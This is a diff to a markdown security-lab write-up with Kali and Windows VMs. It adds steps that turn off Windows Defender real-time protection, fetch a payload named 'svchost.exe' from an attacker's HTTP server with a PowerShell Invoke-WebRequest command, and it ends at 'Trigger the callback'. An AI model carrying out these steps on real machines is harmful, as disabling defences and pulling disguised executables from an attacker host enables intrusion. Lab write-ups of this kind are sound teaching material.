@@ -206,5 +206,21 @@ http://10.0.17.25:8000
 
 7. There should be a plain directory listing page showing **missing.exe**, **svchost.exe**, and anything else in that Kali folder.
 * Output:
+<img width="740" height="630" alt="image" src="https://github.com/user-attachments/assets/927597d5-ea48-41b5-8648-cfa1d9cd1970" />
+
 
 8. Open Windows Security via Windows Search → Virus & threat protection → Manage settings → Temporarily turn off Real-time protection
+* Output:
+<img width="862" height="412" alt="image" src="https://github.com/user-attachments/assets/ab83d28a-055d-44ec-bec6-3fe36355c581" />
+
+9. Downloading missing.exe works but **svchost.exe** failed to download
+10. Navigate back to an Admin PowerShell on Windows VM:
+11. Do this command to:
+````
+Invoke-WebRequest -Uri "http://10.0.17.25:8000/svchost.exe" -OutFile "C:\Users\champuser\Downloads\svchost.exe"
+````
+12. Check Downloads in File Explorer
+* Output:
+<img width="1088" height="424" alt="image" src="https://github.com/user-attachments/assets/3593668f-421e-4895-a638-4b119f411296" />
+
+13. Trigger the callback:
